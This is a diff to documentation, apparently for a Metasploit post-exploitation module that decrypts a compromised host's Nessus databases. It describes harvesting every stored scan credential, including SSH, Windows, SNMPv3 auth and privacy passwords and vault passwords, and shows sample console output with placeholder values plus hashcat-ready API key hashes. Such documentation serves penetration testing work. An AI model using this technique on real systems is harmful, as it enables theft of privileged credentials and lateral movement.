@@ -14,7 +14,13 @@ hardcoded in nessusd/nessuscli (AES-128-OFB), yielding a SQLite
 PASSWD table whose secret derives the per-install file key via
 RC4[0::8]; `global.db` + its WAL then decrypt block-by-block and
 UserApiKeys rows, the PASSWD secret and the file key are
-reported. The FILES action additionally decrypts the looted
+reported. Every named credential field the scanner stores is
+harvested, not just the classic username/password shape - SNMPv3
+authentication/privacy passwords, SNMP community strings,
+escalation and vault passwords all live in their own named
+`CredentialsData` rows and are reported as credentials, with
+everything else shown in a per-credential fields table. The
+FILES action additionally decrypts the looted
 files OPERATOR-SIDE in Ruby (works when transfers are small
 enough; large DBs are covered by the on-target lane).
 
@@ -274,11 +280,24 @@ msf post(linux/gather/nessus_secrets) > run
 [+] Nessus Policy Credentials
 =========================
 
- Service  Auth      Username                   Password                   Domain
- -------  ----      --------                   --------                   ------
- SNMPv3   password  example_snmp_username
- SSH      password  example_username           example_password
- Windows  Password  example_username           example_password           example_domain
+ Service  Auth              Username               Password                   Domain
+ -------  ----              --------               --------                   ------
+ SSH      password          example_username       example_password
+ Windows  Password          example_username       example_password           example_domain
+ SNMPv3   privacy_password  example_snmp_username   example_privacy_password
+ SNMPv3   auth_password     example_snmp_username   example_password
+
+[+] Nessus Policy Credential Fields
+===============================
+
+ Service  User                  Field                    Value
+ -------  ----                  -----                    -----
+ SNMPv3   example_snmp_username  security_level           Authentication and privacy
+ SNMPv3   example_snmp_username  snmp_auth_method         Password Entry
+ SNMPv3   example_snmp_username  port                     161
+ SNMPv3   example_snmp_username  privacy_algorithm        AES
+ SNMPv3   example_snmp_username  auth_algorithm           SHA1
+ SSH      example_username      elevate_privileges_with  Nothing
 
 [*] hashcat-ready hash:salt file: /root/.msf4/loot/20260913163730_default_172.21.0.2_nessus.api_key_h_900799.txt (hashcat -m 20 / john --format=dynamic_4)
 [+] Nessus REST API Keys (stored rows - secret recoverable only at generation)
